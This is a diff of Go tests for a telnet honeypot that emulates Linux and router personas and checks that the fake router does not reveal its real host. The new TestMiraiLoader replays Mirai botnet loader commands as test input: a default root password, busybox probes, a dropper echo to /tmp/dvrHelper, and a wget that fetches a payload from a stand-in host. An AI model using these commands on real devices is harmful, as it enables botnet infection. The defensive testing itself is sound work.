@@ -2,16 +2,21 @@ package telnet
 
 import (
 	"bytes"
+	"context"
 	"io"
 	"net"
+	"net/netip"
+	"path"
 	"slices"
 	"strings"
 	"testing"
 	"time"
 
+	"github.com/the-it-dept/honeypot/internal/access"
 	_ "github.com/the-it-dept/honeypot/internal/cmds/core"
 	_ "github.com/the-it-dept/honeypot/internal/cmds/sys"
 	"github.com/the-it-dept/honeypot/internal/event"
+	"github.com/the-it-dept/honeypot/internal/shell"
 	"github.com/the-it-dept/honeypot/internal/svc"
 	"github.com/the-it-dept/honeypot/internal/testkit"
 )
@@ -25,8 +30,14 @@ type client struct {
 
 func start(t *testing.T, opts map[string]string) *client {
 	t.Helper()
+	return startWith(t, access.Options{}, opts)
+}
+
+func startWith(t *testing.T, logins access.Options, opts map[string]string) *client {
+	t.Helper()
 	d, _, stop := testkit.Deps()
 	t.Cleanup(stop)
+	d.Access = access.New(logins)
 	d.Options = opts
 	s, err := New(d)
 	if err != nil {
@@ -60,7 +71,7 @@ func (c *client) say(s string) {
 }
 
 func TestLinux(t *testing.T) {
-	c := start(t, map[string]string{"reject_first": "1"})
+	c := startWith(t, access.Options{RejectFirst: 1}, nil)
 	hello := c.until(" login: ")
 	if !strings.HasPrefix(hello, "\xff\xfb\x25\xff\xfb\x26\xff\xfd\x18") || !strings.Contains(hello, "\r\nLinux 6.8.0-") {
 		t.Errorf("%q", hello)
@@ -140,6 +151,79 @@ func TestMirai(t *testing.T) {
 	}
 }
 
+// The line every Mirai loader sends to see which way in there is. Each applet shows its usage and ends, and the marker
+// after them comes; nothing waits for more input, which would swallow what the loader sends next.
+func TestMiraiLoader(t *testing.T) {
+	for _, persona := range []string{"linux", "router"} {
+		c := start(t, map[string]string{"persona": persona})
+		c.until("login: ")
+		c.say("root\r\n")
+		c.until("assword: ")
+		c.say("vizxv\r\n")
+		c.until("# ")
+		for _, l := range [][2]string{{"enable", ""}, {"system", ""}, {"shell", ""}, {"sh", ""}, {"/bin/busybox ECCHI", "ECCHI: applet not found\r\n"},
+			{"/bin/busybox wget; /bin/busybox tftp; /bin/busybox ECCHI", "ECCHI: applet not found\r\n"},
+			{"/bin/busybox ftpget; /bin/busybox nc; /bin/busybox telnet; /bin/busybox MIRAI", "MIRAI: applet not found\r\n"},
+			{`echo -ne '\x7f\x45\x4c\x46MARK1' > /tmp/dvrHelper; /bin/busybox ECCHI`, "ECCHI: applet not found\r\n"},
+			{"/bin/busybox wget http://198.51.100.99/mirai.arm -O - > /tmp/x; /bin/busybox ECCHI", "ECCHI: applet not found\r\n"}} {
+			c.say(l[0] + "\r\n")
+			got := c.until("# ")
+			if !strings.Contains(got, l[1]) || strings.Contains(got, "tftp>") || strings.Contains(l[0], "tftp") && strings.Count(got, "Usage: ") != 2 {
+				t.Errorf("%s: %s: %q", persona, l[0], got)
+			}
+		}
+		c.end()
+		if !slices.ContainsFunc(c.log.Events(event.FileUpload), func(e event.Event) bool {
+			return e.File == "/tmp/dvrHelper" && (e.Size == 9 || persona == "linux") // where dash writes it all as it is
+		}) {
+			t.Errorf("%s: the dropper was not kept", persona)
+		}
+		if l := c.log.Events(event.Download); len(l) != 1 || !strings.HasSuffix(l[0].URL, "/mirai.arm") {
+			t.Errorf("%s: %+v", persona, l)
+		}
+	}
+}
+
+// The router says nothing of the server it runs on.
+func TestRouterOfItsOwn(t *testing.T) {
+	d, _, stop := testkit.Deps()
+	defer stop()
+	v, m := newRouter(d.Machine), d.Machine
+	d = v.Deps(d)
+	bad := []string{m.Hostname, m.PrivateIP.String(), m.MAC, "md0", "nvidia", "NVIDIA", "eno1", "eno3", "x86_64", "Ubuntu", "ubuntu", "shared libraries", "/raid", m.Versions.Kernel}
+	ask := func(cmd string) string {
+		sess := svc.NewSession(d.Bus, "telnet", netip.MustParseAddrPort("198.51.100.7:4000"), 23)
+		var out bytes.Buffer
+		ctx, cancel := context.WithTimeout(t.Context(), 300*time.Millisecond)
+		defer cancel()
+		v.New(shell.Options{Deps: d, Sess: sess, Stdin: strings.NewReader(""), Stdout: &out, Stderr: &out, Env: map[string]string{}}).Run(ctx, cmd)
+		said := strings.ReplaceAll(out.String(), cmd, "")
+		for _, w := range bad {
+			if i := strings.Index(said, w); i >= 0 {
+				t.Errorf("%s: says %q: %.300q", cmd, w, said[max(0, i-100):])
+			}
+		}
+		return out.String()
+	}
+	has := map[string]bool{}
+	for _, p := range v.Programs() {
+		has[path.Base(p)] = true
+		ask(p)
+		ask("busybox " + path.Base(p))
+	}
+	for _, n := range shell.Names() {
+		got := ask(n)
+		if e, _ := shell.Lookup(n); !has[n] && !e.Builtin && got != "sh: "+n+": not found\n" {
+			t.Errorf("%s: %.200q", n, got)
+		}
+	}
+	for _, x := range [][2]string{{"df", "overlayfs:/overlay       82476"}, {"ifconfig br-lan", "inet addr:192.168.1.1  Bcast:192.168.1.255  Mask:255.255.255.0"}, {"ip r", "default via 100."}, {"free", "250908"}, {"netstat -tln", "0.0.0.0:23              0.0.0.0:*               LISTEN"}, {"mount", "/dev/root on /rom type squashfs (ro,relatime)"}, {"route -n", "UG"}, {"sh -c 'uname -a'", " armv7l GNU/Linux"}, {"echo uname -m > /tmp/s; sh /tmp/s", "armv7l\n"}, {"chmod +x /tmp/s; /tmp/s", "armv7l\n"}} {
+		if got := ask(x[0]); !strings.Contains(got, x[1]) {
+			t.Errorf("%s: %q, want %q", x[0], got, x[1])
+		}
+	}
+}
+
 func TestOtherProtocols(t *testing.T) {
 	c := start(t, nil)
 	c.say("GET / HTTP/1.1\r\nHost: x\r\n\r\n")
@@ -153,7 +237,7 @@ func TestOtherProtocols(t *testing.T) {
 
 // One that never logs in, sends endless lines or an endless line, costs little and ends.
 func TestHostileLogin(t *testing.T) {
-	c := start(t, map[string]string{"reject_first": "100"})
+	c := startWith(t, access.Options{RejectFirst: 100}, nil)
 	go func() { _, _ = io.WriteString(c, strings.Repeat("a", 1<<20)+"\r\n"+strings.Repeat("x\r\ny\r\n", 100)) }()
 	got, _ := io.ReadAll(c)
 	if n := bytes.Count(got, []byte("Login incorrect")); n != maxTries {
@@ -170,7 +254,7 @@ func TestHostileLogin(t *testing.T) {
 func TestOptions(t *testing.T) {
 	d, _, stop := testkit.Deps()
 	defer stop()
-	for _, o := range []map[string]string{{"persona": "windows"}, {"reject_first": "-2"}, {"x": "y"}} {
+	for _, o := range []map[string]string{{"persona": "windows"}, {"x": "y"}} {
 		d.Options = o
 		if _, err := New(d); err == nil {
 			t.Errorf("%v was taken", o)
